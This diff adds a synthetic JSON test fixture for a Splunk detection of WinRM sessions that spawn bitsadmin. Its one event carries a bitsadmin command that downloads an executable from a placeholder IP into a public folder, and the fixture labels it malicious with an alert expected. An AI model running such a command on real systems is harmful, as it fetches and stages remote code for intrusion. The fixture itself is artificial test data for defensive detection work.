@@ -1,0 +1,23 @@
+{
+  "synthetic": true,
+  "source": "https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_winrm_susp_child_process.yml ; https://lolbas-project.github.io/lolbas/Binaries/Bitsadmin/",
+  "platform": "splunk",
+  "sourcetype": "XmlWinEventLog:Microsoft-Windows-Sysmon/Operational",
+  "label": "malicious",
+  "variant": "WinRM session starts bitsadmin /addfile download (LOLBAS Bitsadmin). Missed before",
+  "expect_alert": true,
+  "result": "not run by CI (no Splunk runner in this repo). Local Python stand-in of the SPL logic (/workspace/stress-work/DAC-WIN-0014/run_fixtures.py, not in repo): alert=true, matches expectation",
+  "events": [
+    {
+      "EventCode": "1",
+      "host": "synthetic-win-01",
+      "UtcTime": "2026-12-24 10:00:00.000",
+      "ParentImage": "C:\\Windows\\System32\\wsmprovhost.exe",
+      "ParentCommandLine": "C:\\Windows\\system32\\wsmprovhost.exe -Embedding",
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "OriginalFileName": "bitsadmin.exe",
+      "CommandLine": "bitsadmin /addfile 1 http://192.0.2.10/a.exe C:\\Users\\Public\\a.exe",
+      "User": "LAB\\synthetic-admin"
+    }
+  ]
+}
